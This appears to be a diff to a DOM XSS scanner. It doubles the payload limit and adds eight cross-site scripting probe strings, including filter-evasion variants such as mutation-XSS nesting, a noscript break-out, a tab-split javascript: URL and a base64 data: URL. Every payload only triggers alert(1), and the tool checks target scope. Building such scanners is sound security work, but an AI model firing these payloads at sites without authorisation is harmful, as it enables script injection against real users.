@@ -10,7 +10,7 @@ Config (--dom-xss dom.json):
   "confirm": true,
   "allow_payload": true,
   "browser": true,
-  "max_payloads": 5,
+  "max_payloads": 10,
   "endpoints": [
     {"path": "/", "param": "q", "hash": false},
     {"path": "/", "hash": true}
@@ -41,6 +41,14 @@ PAYLOADS = [
     '"><svg onload=alert(1)>',
     '<details open ontoggle=alert(1)>',
     'javascript:alert(1)',
+    '<input autofocus onfocus=alert(1)>',
+    '<video><source onerror=alert(1)>',
+    '<svg><animate onbegin=alert(1) attributeName=x dur=1s>',
+    '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)>',
+    '<noscript><p title="</noscript><img src=x onerror=alert(1)>">',
+    '<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;">',
+    'java\tscript:alert(1)',
+    'data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==',
 ]
 
 
@@ -128,7 +136,7 @@ def run(targets: List[str], dom_xss: str = None, auth_token: str = None):
         return []
     scope = scope_mod.current_scope() if hasattr(scope_mod, "current_scope") else None
     host_allow = {(urlparse(t).hostname or "").lower() for t in targets}
-    limit = int(cfg.get("max_payloads", 5))
+    limit = int(cfg.get("max_payloads", 10))
 
     def allowed(candidate):
         if scope is not None:
